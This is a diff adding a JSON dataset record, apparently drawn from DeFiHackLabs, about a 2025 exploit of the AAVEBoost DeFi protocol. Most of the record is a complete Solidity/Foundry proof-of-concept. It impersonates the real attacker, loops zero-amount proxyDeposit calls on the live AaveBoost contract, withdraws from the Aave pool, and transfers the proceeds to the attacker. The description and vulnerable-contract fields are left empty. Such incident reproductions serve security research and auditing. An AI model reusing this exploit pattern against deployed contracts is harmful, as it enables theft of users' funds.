@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250601_aaveboost",
+  "slug": "aaveboost_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AAVEBoost",
+  "attack_date": "2025-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 14.8K USD\n// Attacker : 0x5d4430d14ae1d11526ddac1c1ef01da3b1dae455\n// Attack Contract : https://etherscan.io/address/0x8fa5cf0aa8af0e5adc7b43746ea033ca1b8e68de\n// Vulnerable Contract : \n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xc4ef3b5e39d862ffcb8ff591fbb587f89d9d4ab56aec70cfb15831782239c0ce\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : https://x.com/CertiKAlert/status/1933011428157563188\n// Twitter Guy : https://x.com/CertiKAlert/status/1933011428157563188\n// Hacking God : N/A\n\naddress constant AavePool = 0xf36F3976f288b2B4903aca8c177efC019b81D88B;\naddress constant InitializableAdminUpgradeabilityProxy = 0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9;\naddress constant AaveBoost = 0xd2933c86216dC0c938FfAFEca3C8a2D6e633e2cA;\naddress constant attacker = 0x5D4430D14aE1d11526ddAc1c1eF01DA3b1DaE455;\naddress constant addr = 0x740836C95C6f3F49CccC65A27331D1f225138c39;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 22685443);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9).balanceOf(attacker), 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        deal(address(0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9), address(attC), 48900000000000000000);\n        deal(address(0x740836C95C6f3F49CccC65A27331D1f225138c39), address(attC), 48900000000000000000);\n        attC.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9).balanceOf(attacker), 18);\n    }\n}\n\ncontract AttackerC {\n    function attack() public {\n        require(msg.sender == attacker && tx.origin == attacker, \"auth\");\n\n        uint256 balBoostToken = IInitializableAdminUpgradeabilityProxy(InitializableAdminUpgradeabilityProxy).balanceOf(AaveBoost);\n\n        uint256 limit = balBoostToken / (3 * 10**17);\n        uint256 idx = 0;\n        while (idx < 163) {\n            if (idx < limit) {\n                (bool ok, ) = AaveBoost.call(abi.encodeWithSelector(IAaveBoost.proxyDeposit.selector, InitializableAdminUpgradeabilityProxy, address(this), uint128(0)));\n                ok;\n            }\n            unchecked { idx++; }\n        }\n\n        if (163 >= limit) {\n            uint256 aBal = IInitializableAdminUpgradeabilityProxy(addr).balanceOf(address(this));\n            (bool ok1, ) = AavePool.call(abi.encodeWithSelector(IAavePool.withdraw.selector, InitializableAdminUpgradeabilityProxy, address(this), uint128(aBal), false));\n            ok1;\n            uint256 uBal = IInitializableAdminUpgradeabilityProxy(InitializableAdminUpgradeabilityProxy).balanceOf(address(this));\n            IInitializableAdminUpgradeabilityProxy(InitializableAdminUpgradeabilityProxy).transfer(attacker, uBal);\n        }\n    }\n}\n\ninterface IAavePool {\n\tfunction withdraw(address, address, uint128, bool) external;\n}\ninterface IInitializableAdminUpgradeabilityProxy {\n\tfunction balanceOf(address) external returns (uint256);\n\tfunction transfer(address, uint256) external returns (bool); \n}\ninterface IAaveBoost {\n\tfunction proxyDeposit(address, address, uint128) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-06/AAVEBoost_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/CertiKAlert/status/1933011428157563188"
+    ]
+  }
+}
